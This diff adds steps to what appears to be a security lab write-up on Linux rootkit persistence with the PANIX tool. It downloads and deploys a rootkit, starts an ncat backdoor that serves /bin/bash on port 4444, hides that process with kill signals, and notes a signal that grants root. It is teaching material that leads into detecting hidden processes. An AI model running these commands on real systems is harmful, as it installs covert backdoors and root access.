@@ -114,4 +114,47 @@ We can find a little bit about the connection in ```conn.log``` as well, check i
 
 # Part #4 - Installing and Using PANIX for Persistence
 
-Back on the Ubuntu VM, 
+Back on the Ubuntu VM, download PANIX with:
+
+```curl -sL https://github.com/Aegrah/PANIX/releases/download/panix-v2.0.0/panix.sh -o panix.sh```
+
+and set the permissions to allow execution with ```chmod +x panix.sh```
+
+![image](https://github.com/user-attachments/assets/24749d99-9195-46ae-89a6-67ee912efa19)
+
+Then deploy the rootkit with:
+
+```sudo ./panix.sh --rootkit --secret "P4N1X" --identifier "panix"```
+
+## Deliverable #4: Submit a screenshot with the output of the rootkit installation. This should show how to hide a process and how to gain root access.
+
+![image](https://github.com/user-attachments/assets/040c837c-6633-455a-85ae-e5d05cc9eaee)
+
+![image](https://github.com/user-attachments/assets/1de170fc-fdc4-42b4-a22e-7ac52daf9361)
+
+It tells us that we can hide a process with ```kill -31 pid``` and become root with ```kill -64 pid```
+
+# Part #5 - Hiding a Process with PANIX
+
+In a new Terminal, start a ncat backdoor process with ```ncat -lvp 4444 -e /bin/bash &```
+
+![image](https://github.com/user-attachments/assets/eb1ce9df-d495-4a0d-86b6-0ed5b87d1bcf)
+
+Then in yet another terminal, enter ```sudo netstat -plnt | grep 4444``` to find the **pid** for the **ncat** process
+
+![image](https://github.com/user-attachments/assets/ab0f7c28-af2b-4f5d-8c9e-984820fb791f)
+
+This tells us the **pid** for **ncat** is **15546** 
+
+Based on the command we found in **Part #4**, we can hide the ncat process with ```kill -31 15546```
+
+Then if we run the netstat command again, we can see that the process is now hidden!
+
+## Deliverable #5: Submit a screenshot of hiding the ncat process and then using the netstat process to prove that it is now hidden and no longer in the netstat output.
+
+![image](https://github.com/user-attachments/assets/1c8c4e41-316f-4514-9854-05d18e5cc76e)
+
+# Part #6 - Detecting Hidden Processes
+
+Now we will go over methods of finding hidden processes
+
